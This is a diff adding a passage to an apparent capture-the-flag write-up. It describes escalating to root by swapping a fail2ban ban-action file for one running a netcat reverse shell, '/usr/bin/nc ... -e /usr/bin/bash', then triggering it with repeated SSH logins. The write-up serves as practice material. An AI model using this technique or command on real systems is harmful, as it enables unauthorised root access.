@@ -120,10 +120,40 @@ edited the permissions (chmod 600) and we were off to the races with a shell.
 
 ![image](https://user-images.githubusercontent.com/22461604/196048457-06862e04-9e19-4324-8397-699243e6a623.png)
 
+So we're at the user level now. Privilege escalation on this box was much simpler than the infiltration stage. I think the third or forth command I ran in an attempt to escalate privileges was sudo -l. 
 
+![image](https://user-images.githubusercontent.com/22461604/196048664-8a791f39-3d15-416f-b536-858a0f492fac.png)
 
+And that seems like something interesting. 
 
+Some google research later and there was an article about how you can exploit a configured fail2ban service. 
 
+In essence this service dictates how an the ssh service handles various circumstances, including but not limited to, what happens when an external user tries to log in too many times. 
 
+on a ban (which occurs when someone tries to ssh in with a bad password repeatedly) this file determines what actions are taken
 
+![image](https://user-images.githubusercontent.com/22461604/196048980-a87372f2-acca-4ad9-a3df-88f6eca28cf3.png)
 
+and if we inspect it
+
+![image](https://user-images.githubusercontent.com/22461604/196048854-67cb40b9-f99b-4ca0-abbb-49b15496fc75.png)
+
+We see that this command is run. Now it should be noted that we cannot edit this file directly, but because our user Michael is in the security group
+
+![image](https://user-images.githubusercontent.com/22461604/196049027-905ed2f2-2fb5-4038-aeee-0eaaad02e03b.png)
+
+He can copy and move this file. 
+
+SO by copying it to our home directory, editing that command to a reverse shell command (for example /usr/bin/nc Ip.address.here.at port -e /usr/bin/bash), then removing or moving the original file, then quickly moving in your newly edited poisoned file, and then restarting the service you'll be able to use your new rule to spawn a root shell (as this service runs as root) by spamming the server with ssh requests to log in
+
+![image](https://user-images.githubusercontent.com/22461604/196049311-64916c98-7b9b-41c5-84b0-313febe16989.png)
+
+(remember there's no root password required to sudo this command)
+
+![image](https://user-images.githubusercontent.com/22461604/196049360-19a566a9-1ed1-4f14-839e-a01ab309811a.png)
+
+Just remember to set up your listener at whatever port you decided to edit into your file. I use 1123
+
+Tragically I couldn't get screenshots of most of this process as the third issue I have with this box is that every minute or so this folder is wiped and replaced with fresh files via a cronjob which just seems to be an intentional attempt at being annoying. What system administrator would do that if they didn't know this vulnerability existed?
+
+Regardless using this trick I was able to get root. I like that this box made you use all different kinds of enumeration to reach the eventual solution, i disliked the guesswork and deliberate attempts to sabotage you. All in all i give it a 2/5. 
